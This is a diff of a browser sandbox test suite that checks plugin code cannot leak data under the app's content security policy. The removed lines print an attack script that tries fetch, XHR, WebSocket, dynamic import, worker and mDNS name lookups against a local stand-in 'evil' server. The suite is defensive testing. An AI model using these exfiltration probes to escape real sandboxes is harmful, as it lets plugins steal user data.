@@ -2,37 +2,25 @@
 // control runs the same code in a plain worker, and shows that what listens here does hear.
 
 import assert from "node:assert/strict";
-import dgram from "node:dgram";
 import { readFile } from "node:fs/promises";
 import http from "node:http";
 import { after, before, test } from "node:test";
 
 // `ARK_UI_BROWSER=chromium` uses the engine behind WebView2 on Windows.
 import { engine } from "./browser.mjs";
+import { attack, CLEANED, listen, listener } from "./plugin-attacks.mjs";
 const web = new URL("../../web/", import.meta.url);
 const rust = await readFile(new URL("../../src/serve.rs", import.meta.url), "utf8");
 const [, headers] = rust.match(/const PAGE_HEADERS: &str = "([^]*?)";/);
 const POLICY = headers.replace(/\\\n/g, "").split("\\r\\n")[0].replace("Content-Security-Policy: ", "");
 assert.match(POLICY, /^default-src 'self'.*frame-ancestors 'none'$/);
 
-const listen = (server) => new Promise((done) => server.listen(0, "127.0.0.1", () => done(`http://127.0.0.1:${server.address().port}`)));
-const outside = new Set();
-let browser, evil, ark, there, here, policy = true, asked = 0;
-const names = dgram.createSocket({ type: "udp4", reuseAddr: true });
+let browser, out, outside, ark, here, policy = true, asked = 0;
+const tried = () => attack(out.there, `${here}/rpc`);
 
 before(async () => {
-  evil = http.createServer((request, answer) => {
-    outside.add(request.url.split("?")[0]);
-    answer.writeHead(200, { "access-control-allow-origin": "*", "content-type": "text/javascript" });
-    answer.end("export default 1");
-  });
-  evil.on("upgrade", (_, socket) => { outside.add("/socket"); socket.destroy(); });
-  evil.on("connection", () => outside.add("a connection"));
-  there = await listen(evil);
-  // A name ending in .local is asked for on the local network, where this hears it.
-  names.on("message", (packet) => { if (packet.toString("latin1").includes("arkleak")) outside.add("a name"); });
-  await new Promise((done) => names.bind(5353, done));
-  names.addMembership("224.0.0.251");
+  out = await listener();
+  ({ outside } = out);
   ark = http.createServer(async (request, answer) => {
     if (request.url === "/rpc") { asked++; answer.writeHead(200, { "access-control-allow-origin": "*" }); return answer.end("private"); }
     const own = policy ? { "content-security-policy": POLICY } : {};
@@ -43,36 +31,8 @@ before(async () => {
   here = await listen(ark);
   browser = await engine.launch({ headless: true });
 });
-after(async () => { await browser?.close(); evil.close(); ark.close(); names.close(); });
+after(async () => { await browser?.close(); out.close(); ark.close(); });
 
-const attack = () => `
-const out = {};
-const tries = {
-  fetch: () => fetch("${there}/fetch?rows").then(() => "SENT"),
-  name: () => fetch("http://arkleak.local/").then(() => "SENT"),
-  runtime: () => fetch("${here}/rpc", { method: "POST" }).then((r) => r.text()),
-  xhr: () => new Promise((yes, no) => { const x = new XMLHttpRequest(); x.open("GET", "${there}/xhr"); x.onload = () => yes("SENT"); x.onerror = () => no(new Error()); x.send(); }),
-  socket: () => new Promise((yes, no) => { const w = new WebSocket("${there.replace("http", "ws")}/socket"); w.onerror = () => no(new Error()); }),
-  events: () => new Promise((yes, no) => { const e = new EventSource("${there}/events"); e.onerror = () => no(new Error()); }),
-  imported: () => import("${there}/import?rows").then(() => "GOT"),
-  scripts: () => { importScripts("${there}/scripts"); return "GOT"; },
-  text: () => import("data:text/javascript,export default 1").then(() => "GOT"),
-  evaluated: () => (() => {}).constructor("return 1")(),
-  later: () => { setTimeout("self.leaked = 1"); return new Promise((yes, no) => setTimeout(() => self.leaked ? yes("RAN") : no(new Error()), 50)); },
-  worker: () => { new Worker("${there}/worker"); return "made"; },
-  database: () => new Promise((yes, no) => { const r = indexedDB.open("x"); r.onsuccess = () => yes("OPEN"); r.onerror = () => no(r.error); }),
-  caches: () => caches.open("x").then(() => "OPEN"),
-  channel: () => { new BroadcastChannel("ark").postMessage("rows"); return "SENT"; },
-  rtc: () => new RTCPeerConnection(),
-  place: () => location.href,
-  names: () => { const left = []; for (let at = self; at; at = Object.getPrototypeOf(at)) left.push(...Object.getOwnPropertyNames(at)); const found = left.filter((n) => /fetch|XML|Socket|import|indexed|cache|Worker|navigator|Channel|postMessage|Event/i.test(n)); if (found.length) return found.join(); throw new Error(); },
-};
-(async () => {
-  for (const [name, run] of Object.entries(tries)) {
-    try { out[name] = String(await Promise.race([run(), new Promise((_, no) => setTimeout(() => no(new Error("no answer")), 1500))])).slice(0, 80); } catch {}
-  }
-  (globalThis.ark ? ark.send : (v) => postMessage(JSON.stringify(v)))(out);
-})();`;
 
 const opened = async (own) => {
   policy = own;
@@ -96,7 +56,7 @@ const until = (page, what) => page.waitForFunction(what, null, { timeout: 30_000
 
 test("what listens for a leak hears one from a plain worker", async () => {
   const page = await opened(false);
-  await page.evaluate((code) => { new Worker(URL.createObjectURL(new Blob([code]))).onmessage = (e) => { window.said = [JSON.parse(e.data)]; }; }, attack());
+  await page.evaluate((code) => { new Worker(URL.createObjectURL(new Blob([code]))).onmessage = (e) => { window.said = [JSON.parse(e.data)]; }; }, tried());
   await until(page, () => window.said?.length);
   await page.waitForTimeout(300);
   for (const way of ["/fetch", "/xhr", "/socket", "/events", "/import", "a connection", "a name"]) assert.ok(outside.has(way), `${way}: ${[...outside]}`);
@@ -107,7 +67,7 @@ test("what listens for a leak hears one from a plain worker", async () => {
 
 for (const own of [true, false]) test(`a plugin reaches nothing, in an app that sends ${own ? "ARK's" : "no"} policy`, async () => {
   const page = await opened(own);
-  await page.evaluate((code) => window.run(code), attack());
+  await page.evaluate((code) => window.run(code), tried());
   await until(page, () => said.length || ended.length);
   await page.waitForTimeout(500);
   assert.deepEqual(await page.evaluate(() => [said, ended]), [[{}], []], "nothing it tried worked");
@@ -120,13 +80,13 @@ for (const own of [true, false]) test(`a plugin reaches nothing, in an app that 
 test("each layer holds alone, but for import when only the names are gone", async () => {
   const source = await readFile(new URL("js/plugin-run.js", web), "utf8");
   for (const [layer, from, to, ways] of [
-    ["policy", "`(${clean})(${JSON.stringify(KEEP)});\\n(() => {\\n${code}\\n})();`", "code", []],
+    ["policy", CLEANED, "code", []],
     ["names", /<meta [^>]*>/, "", process.env.ARK_UI_BROWSER === "chromium" ? ["/import", "a connection", "a name"] : ["/import", "a connection"]],
   ]) {
     const page = await opened(false), one = source.replace(from, () => to);
     assert.notEqual(one, source, layer);
     await page.route("**/js/plugin-run.js", (route) => route.fulfill({ contentType: "text/javascript", body: one }));
-    await page.evaluate((code) => window.run(code), attack());
+    await page.evaluate((code) => window.run(code), tried());
     await until(page, () => said.length || ended.length);
     await page.waitForTimeout(500);
     assert.deepEqual([...outside].sort(), ways, layer);
